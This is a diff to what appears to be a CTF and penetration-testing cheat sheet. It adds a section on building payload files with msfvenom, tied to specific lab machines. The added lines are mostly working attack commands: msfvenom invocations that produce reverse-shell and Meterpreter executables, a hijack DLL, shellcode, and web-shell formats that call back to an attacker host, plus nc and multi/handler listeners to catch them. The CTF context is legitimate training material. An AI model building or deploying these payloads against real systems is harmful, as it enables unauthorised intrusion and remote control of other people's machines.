@@ -205,7 +205,7 @@ rlwrap nc -lvnp 4444
 
 - `-l` listen · `-v` verbose · `-n` no DNS lookups · `-p` port · `rlwrap` gives you arrow keys and history.
 - For the reverse-shell one-liner itself, use a generator such as revshells.com and pick the language the target has.
-- Catching Meterpreter or a staged payload? `nc` can't; use Metasploit's [`multi/handler`](#mf-listener-as-a-job).
+- Catching Meterpreter or a staged payload? `nc` can't; use Metasploit's [`multi/handler`](#mf-listener-as-a-job). To build a payload file (`.exe`, `.elf`, `.dll`, web shell), see [msfvenom](#mf-payload-files-with-msfvenom).
 
 **Make the shell usable**
 
@@ -561,6 +561,7 @@ x86_64-w64-mingw32-gcc poc.c -o poc.exe -municode -lole32 -loleaut32 -luuid
 - `x86_64-w64-mingw32-gcc` builds a 64-bit Windows `.exe` from C on Kali (`sudo apt install mingw-w64`) · `-municode` for PoCs whose entry point is `wmain` · `-lole32 -loleaut32 -luuid` link the COM libraries that PoCs touching Windows services usually need.
 - Find candidates from the build number (nmap's `rdp-ntlm-info` shows it, or `systeminfo` on the box) and search a PoC index for recent local privilege-escalation bugs.
 - Check `whoami` the moment the callback lands. On DarkTrust, Trustfall ([CVE-2026-88235](/writeups/machines/darktrust/)) got a DLL loaded by a Windows component, but it ran as `NETWORK SERVICE`, not SYSTEM. That's why "add sarah to Administrators" failed. `SeImpersonate` + GodPotato (above) finished it.
+- A PoC that plants a DLL still needs the DLL itself: build it with [msfvenom](#mf-payload-files-with-msfvenom) `-f dll`.
 
 *Seen in:* [DarkTrust](/writeups/machines/darktrust/).
 
@@ -782,6 +783,41 @@ Format: `OS/arch/shell/connection`, e.g. `linux/x64/meterpreter/reverse_tcp`
 | `reverse_tcp` | Default: target connects back to you |
 | `reverse_https` | Only web traffic is allowed out |
 | `bind_tcp` | Target can't reach you, but you can reach it |
+
+### MF: Payload files with msfvenom
+
+`msfvenom` builds the same payloads as files: a program to upload, a DLL for a hijack, a web shell, or shellcode for a PoC. It attacks nothing by itself, so reach for it at any stage that needs "something that runs and calls back": foothold, lateral movement or privesc.
+
+```bash
+msfvenom -l payloads | grep windows/x64
+msfvenom --list formats
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=443 -f exe -o rev.exe
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=$LHOST LPORT=443 -f elf -o rev.elf
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=9001 -f dll -o tzres.dll
+msfvenom -p windows/x64/exec CMD='whoami > C:\Users\Public\who.txt' -f dll -o test.dll
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$LHOST LPORT=4444 -f exe -o met.exe
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=$LHOST LPORT=443 -f c -b '\x00'
+```
+
+- `-p` payload (same names as [Choosing a payload](#mf-choosing-a-payload)) · `LHOST=` / `LPORT=` payload options, written without dashes · `-f` output format · `-o` output file.
+- `-l payloads` / `--list formats` show what exists. Pipe through `grep`, because the lists are long.
+- `exec CMD=` runs one command and doesn't call back. It's a quick way to test that your file runs at all, and as whom.
+- `-b '\x00'` avoids bad bytes in shellcode (msfvenom picks an encoder to do it). With too many bad bytes it gives up, and you write the shellcode yourself, as in [Execute](/writeups/challenges/pwn/execute/).
+
+| `-f` | Use it for |
+| --- | --- |
+| `exe` / `elf` | A program you upload and run (Windows / Linux) |
+| `dll` | A DLL that another process loads (DLL hijack, a privesc PoC that plants one) |
+| `aspx` / `php` / `war` / `jsp` | A file the web server runs, for a file-upload bug (pick its language) |
+| `raw` / `c` / `python` | Shellcode to paste into an exploit or PoC |
+
+**Catching what it sends**
+
+- `shell_reverse_tcp` (underscore, stageless) is a plain shell: `rlwrap nc -lvnp 443` catches it.
+- `shell/reverse_tcp` and anything with `meterpreter/` are staged. They need [`multi/handler`](#mf-listener-as-a-job) with the **exact same** payload, `LHOST` and `LPORT`.
+- When it lands, run `whoami` (or `getuid`) first. The process that ran your file decides who you are, and on DarkTrust that was `NETWORK SERVICE`, not SYSTEM.
+
+*Seen in:* [DarkTrust](/writeups/machines/darktrust/) (`-f dll`, `exec` and `shell_reverse_tcp`), [Execute](/writeups/challenges/pwn/execute/) (too many blacklisted bytes for msfvenom).
 
 ### MF: Before every run
 
